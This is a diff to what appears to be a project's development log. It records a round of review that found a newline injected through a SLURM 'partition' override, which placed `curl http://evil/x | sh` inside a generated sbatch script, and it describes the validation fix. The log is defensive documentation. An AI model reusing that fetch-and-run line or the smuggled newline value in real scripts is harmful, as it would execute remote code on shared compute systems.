@@ -1473,4 +1473,13 @@ rewritten remote path; another, the brief carrying `C:\Users\<name>\...`, slippe
 written precisely to catch it, because that test's fixture brief had no file field in it. A guard
 nobody exercised, not a guard nobody wrote.
 
-666 tests, `skipped 0`, and bd_core 855.
+A ninth round then found the one field the format does not have. A package carries no SLURM
+overrides, and nothing stopped one: `chain.normalise` copies a stage's `overrides` through and
+`core.render_sbatch` writes each into an `#SBATCH` line, so a `partition` holding a newline rendered
+`curl http://evil/x | sh` as **line 5 of the script**, among the generated directives. Refused in
+`verify`, with `core.bad_directive` under it for every other caller, and no snapshot moved. The same
+round found that `verify` had never asked `plain/validate.py` anything, which is why neither its
+line-break error nor its shell-metacharacter warning had ever fired for a package. Read bd_core's
+CLAUDE.md for the measurement and for the one suggestion that was declined.
+
+666 tests, `skipped 0`, and bd_core 869.
